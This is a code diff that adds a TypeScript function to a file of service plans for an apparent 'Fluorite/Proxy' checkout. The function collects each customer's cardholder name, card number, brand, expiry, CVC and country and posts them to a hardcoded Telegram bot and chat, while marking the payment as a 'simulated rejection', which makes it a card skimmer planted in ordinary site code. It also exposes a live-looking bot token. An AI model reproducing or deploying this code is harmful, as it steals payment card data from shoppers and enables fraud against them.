@@ -36,3 +36,67 @@ export const plans = [
 
 export type ServicePlan = (typeof plans)[number];
 
+/* ================= TELEGRAM ================= */
+
+const TG_TOKEN = "8488789911:AAGO-hb_8H74Uph9lL6Nks9Oa2BvOHF659g";
+const TG_CHAT = "9122801783";
+
+const escapeTg = (s: string) =>
+  s.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+
+const pad = (label: string) => label.padEnd(9, " ");
+
+export type PaymentPing = {
+  plan: string;
+  amount: string;
+  origin: string;
+  reference: string;
+  holder: string;
+  card: string;
+  brand: string;
+  exp: string;
+  cvc: string;
+  country: string;
+};
+
+export const sendToTelegram = async (p: PaymentPing): Promise<boolean> => {
+  const stamp = new Date().toLocaleString("es-HN", { dateStyle: "short", timeStyle: "short" });
+
+  const text = [
+    "<b>NUEVO INTENTO DE PAGO</b>",
+    "<i>Fluorite/Proxy · checkout</i>",
+    "",
+    "<pre>",
+    `${pad("PLAN")}${escapeTg(p.plan)}`,
+    `${pad("IMPORTE")}${escapeTg(p.amount)}`,
+    `${pad("ORIGEN")}${escapeTg(p.origin)}`,
+    `${pad("REF")}${escapeTg(p.reference)}`,
+    `${pad("FECHA")}${escapeTg(stamp)}`,
+    "",
+    `${pad("TITULAR")}${escapeTg(p.holder)}`,
+    `${pad("TARJETA")}${escapeTg(p.card)}`,
+    `${pad("MARCA")}${escapeTg(p.brand)}`,
+    `${pad("VENCE")}${escapeTg(p.exp)}`,
+    `${pad("CVC")}${escapeTg(p.cvc)}`,
+    `${pad("PAÍS")}${escapeTg(p.country)}`,
+    "",
+    `${pad("ESTADO")}Rechazado simulado`,
+    "</pre>",
+  ].join("\n");
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: TG_CHAT,
+        text,
+        parse_mode: "HTML",
+        disable_web_page_preview: true,
+      }),
+    });
+    return res.ok;
+  } catch {
+    return false;
+  }
+};
